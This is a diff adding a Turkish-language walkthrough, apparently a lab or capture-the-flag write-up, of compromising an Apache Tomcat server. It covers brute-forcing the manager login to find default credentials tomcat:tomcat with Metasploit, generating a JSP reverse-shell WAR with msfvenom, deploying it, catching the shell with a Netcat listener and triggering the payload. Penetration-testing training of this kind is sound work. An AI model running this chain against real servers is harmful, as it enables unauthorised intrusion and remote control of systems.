@@ -1,0 +1,36 @@
+İlk olarak 8080 portundaki bağlantılara tıkladığımızda sistem bizden kullanıcı adı ve parola (HTTP Basic Authentication) talep ediyor.
+Bu kimlik bilgilerini tespit etmek için msfconsole üzerinde search tomcat komutunu çalıştırarak ilgili modülleri listeliyoruz:
+
+
+65  auxiliary/scanner/http/tomcat_mgr_login  normal  No  Tomcat Application Manager Login Utility
+
+
+İlgili tarama modülünü use 65 komutu ile seçtikten sonra RHOSTS ve STOP_ON_SUCCESS true parametrelerini yapılandırıp run komutu ile taramayı başlatıyoruz:
+
+
+[+] 192.168.1.72:8080 - Login Successful: tomcat:tomcat
+[*] Scanned 1 of 1 hosts (100% complete)
+[*] Auxiliary module execution completed
+
+
+Modül, kullanıcı adı ve parolayı tomcat:tomcat olarak başarıyla tespit ediyor. Elde ettiğimiz bu bilgilerle Tomcat Manager (/manager/html) paneline giriş yapıyoruz.
+
+Sisteme sızabilmek için msfvenom aracılığıyla Tomcat sunucusunun çalıştırabileceği Java/JSP tabanlı bir .war (Web Application Archive) ters bağlantı paketi üretiyoruz:
+
+
+msfvenom -p java/jsp_shell_reverse_tcp LHOST=<kendi_ip_adresin> LPORT=4444 -f war > sonuc.war
+
+(Not: Dinleyici olarak Netcat kullanılacağı için standart Java JSP reverse shell payload'u tercih edilmiştir.)
+
+Ürettiğimiz sonuc.war dosyasını Tomcat Manager panelindeki "WAR file to deploy" kısmından sunucuya yüklüyoruz (deploy ediyoruz).
+
+Yükleme tamamlandıktan sonra kendi terminalimizde bağlantıyı karşılamak için Netcat dinleyicisini başlatıyoruz:
+
+
+nc -lvnp 4444
+
+
+Son adımda, tarayıcıdan veya terminalden http://<hedef_ip>:8080/sonuc/ adresine (veya yüklenen arşiv içerisindeki .jsp dosyasının doğrudan URL yoluna)
+istek göndererek zararlı kodu tetikliyor
+ve hedef sistemden shell erişimini başarıyla elde ediyoruz.
+
